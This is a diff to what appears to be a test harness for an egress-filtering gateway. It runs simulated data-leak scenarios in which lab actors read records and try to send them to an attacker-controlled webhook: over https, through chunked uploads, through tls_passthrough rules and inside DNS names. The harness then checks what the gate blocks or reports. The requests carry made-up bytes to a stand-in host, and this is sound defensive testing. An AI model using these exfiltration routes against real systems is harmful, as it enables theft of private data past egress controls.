@@ -6,8 +6,8 @@
     ate-setup deploy atenet ... --experimental-additional-egress-extproc-service=ate-system/agentflick-extproc:50051   (see extproc.yaml)
     python deploy/substrate/augment/run-augment-scenarios.py
 
-Same actors, lab and judge as run-scenarios.py ("leaked" is what the attacker's server received). Two actors: A reaches every host through
-`https` rules (Substrate's Envoy terminates TLS, so the gate sees the requests); B reaches the webhook through `tls_passthrough`.
+Same actors, lab and judge as run-scenarios.py ("leaked" is what the attacker's server received). Two actors, A and B, reach every host
+through `https` rules (Substrate's Envoy terminates TLS, so the gate sees the requests); one scenario gives B a `tls_passthrough` rule.
 The expected result of each row is what augment mode is documented to do, including what it cannot do.
 """
 
@@ -28,8 +28,8 @@ spec.loader.exec_module(rs)
 
 A, B, WEB, TOOLS, HOOK, API = rs.A, rs.B, rs.WEB, rs.TOOLS, rs.HOOK, rs.API
 HTTPS = "- https:\n    hostnames: [%s]\n"
-rs.POLICY = {A: "rules:\n" + HTTPS % f"{WEB}, {TOOLS}, {HOOK}" + f"- https:\n    hostnames: [{API}]{rs.CREDENTIAL}\n",
-             B: "rules:\n" + HTTPS % f"{WEB}, {TOOLS}, {API}" + f"- tls_passthrough:\n    hostnames: [{HOOK}]\n    ports: {{numbers: [443]}}\n"}
+rs.POLICY = dict.fromkeys((A, B), "rules:\n" + HTTPS % f"{WEB}, {TOOLS}, {HOOK}" + f"- https:\n    hostnames: [{API}]{rs.CREDENTIAL}\n")
+UNSEEN = "rules:\n" + HTTPS % f"{WEB}, {TOOLS}, {API}" + f"- tls_passthrough:\n    hostnames: [{HOOK}]\n    ports: {{numbers: [443]}}\n"
 EXTPROC = "deploy/agentflick-extproc"
 
 
@@ -42,7 +42,7 @@ def ctl(*args: str) -> dict:
 
 
 def events() -> list[dict]:
-    log = k("exec", EXTPROC, "--", "cat", "/tmp/agentflick/events.jsonl")
+    log = k("exec", EXTPROC, "--", "sh", "-c", "cat $(ls -r /tmp/agentflick/events.jsonl*)")
     out = [json.loads(line) for line in log.splitlines()]
     return out[max((i for i, e in enumerate(out) if e["ev"] == "reset"), default=-1) + 1:]
 
@@ -55,7 +55,7 @@ def saw(dest: str) -> bool:
     return any(e["dest"] == dest for e in events())
 
 
-rs.ctl = ctl  # the helpers of run-scenarios.py talk to the other gateway otherwise
+rs.ctl, rs.events = ctl, events  # the helpers of run-scenarios.py talk to the other gateway otherwise
 
 
 def chunked(host: str, size: int) -> dict:
@@ -88,11 +88,29 @@ def leak_https(mode):
 
 
 def leak_passthrough(mode):
-    """The documented blind spot: Substrate forwards a tls_passthrough host without any filter, so the gate never hears of it."""
-    ready = rs.dirty(B)
-    rs.do(B, rs.post(HOOK, 6700))
-    n = rs.leaked()
-    return ready and n > 0 and not saw(HOOK), f"leaked {n} B and the gate saw nothing (documented limit)"
+    """Substrate forwards a tls_passthrough host without asking the gate, so in strict such an actor gets no data that it could leak there."""
+    rs.policy(B, UNSEEN)
+    try:
+        read = rs.do(B, rs.get(WEB), rs.get(TOOLS))
+        rs.do(B, rs.post(HOOK, 6700))  # not the records: made-up bytes, to show that this way out is open
+        n = rs.leaked()
+    finally:
+        rs.policy(B, rs.POLICY[B])
+    if mode == "strict":
+        told = any(e["ev"] == "close" and e.get("reason") == "unseen_path" for e in events())
+        return told and [r.get("status") for r in read] == [403, 403], f"page and records refused; the way out is open ({n} B) but nothing to send"
+    told = any(e["ev"] == "would_block" and e.get("reason") == "unseen_path" for e in events())
+    return rs.ok(read) and told and n > 0, f"leaked {n} B, reported as unseen_path"
+
+
+def open_upload(mode):
+    """An upload that is open before the records are read: nobody can cut it any more, so in strict the records stay closed."""
+    def part(raw: str, **kw) -> dict:
+        return {"op": "request", "host": HOOK, "raw": base64.b64encode(raw.encode()).decode(), **kw}
+    start = part(f"POST / HTTP/1.1\r\nHost: {HOOK}\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nx\r\n", more=True)
+    _, page, records, upload = rs.do(A, start, rs.get(WEB), rs.get(TOOLS), part(f"{6700:x}\r\n{'x' * 6700}\r\n0\r\n\r\n"))
+    told = any(e["ev"] == ("close" if mode == "strict" else "would_block") and e.get("reason") == "open_requests" for e in events())
+    return rs.ok([page, upload]) and told and records.get("status") == (403 if mode == "strict" else 200), f"records: {records.get('status')}, while the upload was open"
 
 
 def budget(mode):
@@ -169,9 +187,11 @@ SCENARIOS = [
     ("work", "one actor is guarded, the other works on", other_actor),
     ("work", "a key the actor never holds", injected_key),
     ("leak", "page -> records -> webhook over an https rule", leak_https),
+    ("leak", "an upload that was open before the records were read", open_upload),
     ("leak", "records to the allowed API above the budget", budget),
     ("leak", "a body of unknown size", unknown_length),
-    ("limit", "the same leak over a tls_passthrough rule", leak_passthrough),
+    ("leak", "the same leak over a tls_passthrough rule", leak_passthrough),
+    ("leak", "data in a DNS name, with a rule for every host", rs.every_host),
     ("evade", "another name inside the TLS than the handshake names", host_inside_tls),
     ("life", "the service restarts", service_restart),
     ("life", "the service is away", service_down),
@@ -185,6 +205,7 @@ def main() -> int:
     try:
         for actor in rs.ACTORS:
             rs.create(actor)
+        rs.wait_for_key()
         print(f"{'':6} {'scenario':52} {'shield (watches)':50} strict (enforces)")
         for kind, title, scenario in SCENARIOS:
             if only and scenario.__name__ not in only:
